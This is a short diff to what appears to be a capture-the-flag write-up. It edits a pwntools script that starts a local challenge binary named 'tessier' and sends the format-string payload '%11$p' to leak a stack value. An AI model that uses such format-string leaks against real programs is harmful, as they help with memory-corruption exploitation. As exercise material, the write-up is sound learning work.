@@ -44,7 +44,6 @@ It is strictly the same as level09.
 ```python
 from pwn import *
 
-elf = context.binary = ELF('./tessier')
 p = process('./tessier')
 
 p.sendlineafter(b"[T-A] Session tag: ", b'%11$p')
